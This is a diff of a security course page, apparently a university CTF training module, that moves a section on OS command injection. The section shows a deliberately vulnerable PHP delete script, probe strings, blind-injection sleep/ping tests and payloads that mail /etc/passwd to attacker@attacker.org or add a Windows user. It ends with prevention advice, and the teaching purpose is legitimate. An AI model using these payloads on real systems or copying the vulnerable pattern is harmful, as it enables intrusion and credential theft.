@@ -81,6 +81,107 @@ Moreover, to make the attacker’s job harder or prevent it altogether, you can 
 1. How Far Does This Go? ([https://sss-ctf.security.cs.pub.ro/challenges?category=web-sessions](https://sss-ctf.security.cs.pub.ro/challenges?category=web-sessions))  
 2. Mind Your Own Business ([https://sss-ctf.security.cs.pub.ro/challenges?category=web-sessions](https://sss-ctf.security.cs.pub.ro/challenges?category=web-sessions))  
   
+# Command Injection
+
+Injection attacks refer to a broad class of attack vectors. In an injection attack, an attacker supplies untrusted input to a program. This input gets processed by an interpreter as part of a command or query. In turn, this alters the execution of that program.  
+  
+Injections are amongst the oldest and most dangerous attacks aimed at web applications. They can lead to data theft, data loss, loss of data integrity, denial of service, as well as full system compromise. The primary reason for injection vulnerabilities is usually insufficient user input validation. Some examples include: **SQL injection (SQLi)**, **Cross-site Scripting (XSS)** and **Code Injection**.  
+  
+**Command injection** is an attack in which the goal is execution of arbitrary commands on the host operating system via a vulnerable application. Command injection attacks are possible when an application passes unsafe user supplied data (forms, cookies, HTTP headers etc.) to a system shell. In this attack, the attacker-supplied operating system commands are usually executed with the privileges of the vulnerable application.  
+  
+**Example**  
+The following PHP code snippet is vulnerable to a command injection attack:  
+`<?php`  
+`print("Please specify the name of the file to delete");`  
+`$file=$_GET['filename'];`  
+`system("rm $file");`  
+`?>`  
+  
+The following request and response is an example of a successful attack:  
+  
+Request  
+`http://127.0.0.1/delete.php?filename=bob.txt;id`  
+  
+Response  
+`Please specify the name of the file to delete`  
+`uid=33(www-data) gid=33(www-data) groups=33(www-data)`  
+
+## Exploiting a Command Injection vulnerability
+
+First, you need to find all the places where your application invokes a system command to perform an operation. The following list compiles popular functions attacked during command injection:  
+  
+| Function                                                 | Language      |
+| -------------------------------------------------------- | ------------- |
+| `system`, `execlp`, `execvp`, `ShellExecute`, `_wsystem` | C/C++         |
+| `Runtime.exec`                                           | Java          |
+| `exec`, `eval`	                                   | PHP           |
+| `exec`, `open`, `eval`                                   | Perl          |
+| `exec`, `eval`, `execfile`, `input`                      | Python        |
+| `Shell`, `ShellExecuteForExplore`, `ShellExecute`        | Visual Basic  |
+  
+After finding these places, start exploring how the application handles the basic characters needed for command injection.  
+  
+The following two strings are good to try as they contain both commands and command injection characters:  
+  
+`abc;dir C:|xyz&netstat` (Windows)  
+  
+`abc;ls|cp&rm` (UNIX)  
+  
+If the application doesn’t give an error message because of the special characters then there is a chance that it suffers from a command injection bug.
+A file not found error rather than an invalid data format error is a good hint that the application is processing the special characters as part of the file. For example, you might get a file not found error when using the following string:  
+  
+`file.txt|dir c:`  
+  
+This is because the application is calling exec() with the following string:  
+  
+`cmd /c type "c:\public_html\user_files\file.txt|dir c:"`  
+  
+For the input string to execute the directory listing command you need to close the double quotes before appending the extra command:  
+  
+`file.txt"|dir c:`  
+  
+Pay extra attention to quotes and double quotes since omitting them can easily result in the injection string treated as data.  
+  
+## Exercises  
+  
+1. Did Anybody Say Hashing? ([https://sss-ctf.security.cs.pub.ro/challenges?category=web-sessions](https://sss-ctf.security.cs.pub.ro/challenges?category=web-sessions))  
+
+## Blind OS Command Injection
+
+Many instances of OS command injection are blind vulnerabilities. This means that the application does not return the output from the command within its HTTP response. Blind vulnerabilities can still be exploited, but different techniques are required.  
+  
+**Detection**  
+  
+You can use an injected command that will trigger a time delay, allowing you to confirm that the command was executed based on the time that the application takes to respond. The ping command is an effective way to do this, as it lets you specify the number of ICMP packets to send, and therefore the time taken for the command to run:  
+  
+`& ping -c 10 127.0.0.1 &`  
+  
+This command will cause the application to ping its loopback network adapter for 10 seconds.  
+  
+Another method is to chain to the end of the input the linux command “sleep”, such as:  
+  
+`http://ci.example.org/blind.php?address=127.0.0.1 && sleep 10`  
+  
+With this request the output, if vulnerable, would come through as expected with the “Success” message, however it would take a noticeable amount of time to return – something around 10 seconds longer than without the payload. To determine if this was just a laggy server or not you could try multiple different delay levels to see if the received delay matches the expected amount. So sleep 10 causes approximately a 10 second delay and sleep 30 causes approximately a 30 second delay, reducing the likelihood that this is a false positive.  
+  
+Useful commands to keep in mind when exploiting a blind OS command injection:  
+  
+| Command                                            | Explanation                                 |
+| -------------------------------------------------- | ------------------------------------------- |
+| `file.txt;mail attacker@attacker.org </etc/passwd` | Emails the attacker the server’s passwords  |
+| `file.txt \| net user /add "hacker"`               | Adds hacker to the Windows user database    |
+| `file.txt;ping%20attacker_site`	             | Pings the attacker site                     |
+
+**Prevention**  
+  
+If possible, applications should avoid incorporating user-controllable data into operating system commands. In almost every situation, there are safer alternative methods of performing server-level tasks, which cannot be manipulated to perform additional commands than the one intended.  
+  
+If it is considered unavoidable to incorporate user-supplied data into operating system commands, the following layers of defense should be used to prevent attacks:  
+  
+* The user data should be strictly validated. Ideally, a whitelist of specific accepted values should be used. Otherwise, only short alphanumeric strings should be accepted. Input containing any other data, including any conceivable shell metacharacter or whitespace, should be rejected.  
+* Most web frameworks do provide their own set of APIs that have been thoroughly tested and should be used for input validation and interpretation (e.g. commands, SQL queries etc). There is no need to reinvent the wheel when there are safer alternatives.  
+* The application should use command APIs that launch a specific process via its name and command-line parameters, rather than passing a command string to a shell interpreter that supports command chaining and redirection. For example, the Java API Runtime.exec and the ASP.NET API Process. Start do not support shell metacharacters.
+
 # Google Hacking - Google Dorking
 
 A Google Dork, also known as Google Dorking or Google hacking, is a valuable resource for security researchers. For the average person, Google is just a search engine used to find text, images, videos, and news. However, in the infosec world, Google is a useful hacking tool.  
@@ -216,107 +317,7 @@ Example of searches to access security webcams:
 Good starting point: https://www.exploit-db.com/google-hacking-database  
   
 **NOTE:** Keep in mind that intentionally accessing a computer without authorization is illegal in most countries. Therefore, guessing the credentials of a webcam or testing the default ones is in a grey area.  
-  
-# Command Injection
-
-Injection attacks refer to a broad class of attack vectors. In an injection attack, an attacker supplies untrusted input to a program. This input gets processed by an interpreter as part of a command or query. In turn, this alters the execution of that program.  
-  
-Injections are amongst the oldest and most dangerous attacks aimed at web applications. They can lead to data theft, data loss, loss of data integrity, denial of service, as well as full system compromise. The primary reason for injection vulnerabilities is usually insufficient user input validation. Some examples include: **SQL injection (SQLi)**, **Cross-site Scripting (XSS)** and **Code Injection**.  
-  
-**Command injection** is an attack in which the goal is execution of arbitrary commands on the host operating system via a vulnerable application. Command injection attacks are possible when an application passes unsafe user supplied data (forms, cookies, HTTP headers etc.) to a system shell. In this attack, the attacker-supplied operating system commands are usually executed with the privileges of the vulnerable application.  
-  
-**Example**  
-The following PHP code snippet is vulnerable to a command injection attack:  
-`<?php`  
-`print("Please specify the name of the file to delete");`  
-`$file=$_GET['filename'];`  
-`system("rm $file");`  
-`?>`  
-  
-The following request and response is an example of a successful attack:  
-  
-Request  
-`http://127.0.0.1/delete.php?filename=bob.txt;id`  
-  
-Response  
-`Please specify the name of the file to delete`  
-`uid=33(www-data) gid=33(www-data) groups=33(www-data)`  
-
-## Exploiting a Command Injection vulnerability
-
-First, you need to find all the places where your application invokes a system command to perform an operation. The following list compiles popular functions attacked during command injection:  
-  
-| Function                                                 | Language      |
-| -------------------------------------------------------- | ------------- |
-| `system`, `execlp`, `execvp`, `ShellExecute`, `_wsystem` | C/C++         |
-| `Runtime.exec`                                           | Java          |
-| `exec`, `eval`	                                   | PHP           |
-| `exec`, `open`, `eval`                                   | Perl          |
-| `exec`, `eval`, `execfile`, `input`                      | Python        |
-| `Shell`, `ShellExecuteForExplore`, `ShellExecute`        | Visual Basic  |
-  
-After finding these places, start exploring how the application handles the basic characters needed for command injection.  
-  
-The following two strings are good to try as they contain both commands and command injection characters:  
-  
-`abc;dir C:|xyz&netstat` (Windows)  
-  
-`abc;ls|cp&rm` (UNIX)  
-  
-If the application doesn’t give an error message because of the special characters then there is a chance that it suffers from a command injection bug.
-A file not found error rather than an invalid data format error is a good hint that the application is processing the special characters as part of the file. For example, you might get a file not found error when using the following string:  
-  
-`file.txt|dir c:`  
-  
-This is because the application is calling exec() with the following string:  
-  
-`cmd /c type "c:\public_html\user_files\file.txt|dir c:"`  
-  
-For the input string to execute the directory listing command you need to close the double quotes before appending the extra command:  
-  
-`file.txt"|dir c:`  
-  
-Pay extra attention to quotes and double quotes since omitting them can easily result in the injection string treated as data.  
-  
-## Exercises  
-  
-1. Did Anybody Say Hashing? ([https://sss-ctf.security.cs.pub.ro/challenges?category=web-sessions](https://sss-ctf.security.cs.pub.ro/challenges?category=web-sessions))  
-
-## Blind OS Command Injection
-
-Many instances of OS command injection are blind vulnerabilities. This means that the application does not return the output from the command within its HTTP response. Blind vulnerabilities can still be exploited, but different techniques are required.  
-  
-**Detection**  
-  
-You can use an injected command that will trigger a time delay, allowing you to confirm that the command was executed based on the time that the application takes to respond. The ping command is an effective way to do this, as it lets you specify the number of ICMP packets to send, and therefore the time taken for the command to run:  
-  
-`& ping -c 10 127.0.0.1 &`  
-  
-This command will cause the application to ping its loopback network adapter for 10 seconds.  
-  
-Another method is to chain to the end of the input the linux command “sleep”, such as:  
-  
-`http://ci.example.org/blind.php?address=127.0.0.1 && sleep 10`  
-  
-With this request the output, if vulnerable, would come through as expected with the “Success” message, however it would take a noticeable amount of time to return – something around 10 seconds longer than without the payload. To determine if this was just a laggy server or not you could try multiple different delay levels to see if the received delay matches the expected amount. So sleep 10 causes approximately a 10 second delay and sleep 30 causes approximately a 30 second delay, reducing the likelihood that this is a false positive.  
-  
-Useful commands to keep in mind when exploiting a blind OS command injection:  
-  
-| Command                                            | Explanation                                 |
-| -------------------------------------------------- | ------------------------------------------- |
-| `file.txt;mail attacker@attacker.org </etc/passwd` | Emails the attacker the server’s passwords  |
-| `file.txt \| net user /add "hacker"`               | Adds hacker to the Windows user database    |
-| `file.txt;ping%20attacker_site`	             | Pings the attacker site                     |
-
-**Prevention**  
-  
-If possible, applications should avoid incorporating user-controllable data into operating system commands. In almost every situation, there are safer alternative methods of performing server-level tasks, which cannot be manipulated to perform additional commands than the one intended.  
-  
-If it is considered unavoidable to incorporate user-supplied data into operating system commands, the following layers of defense should be used to prevent attacks:  
-  
-* The user data should be strictly validated. Ideally, a whitelist of specific accepted values should be used. Otherwise, only short alphanumeric strings should be accepted. Input containing any other data, including any conceivable shell metacharacter or whitespace, should be rejected.  
-* Most web frameworks do provide their own set of APIs that have been thoroughly tested and should be used for input validation and interpretation (e.g. commands, SQL queries etc). There is no need to reinvent the wheel when there are safer alternatives.  
-* The application should use command APIs that launch a specific process via its name and command-line parameters, rather than passing a command string to a shell interpreter that supports command chaining and redirection. For example, the Java API Runtime.exec and the ASP.NET API Process. Start do not support shell metacharacters.  
+    
 
 ## More Exercises on PortSwigger 
   
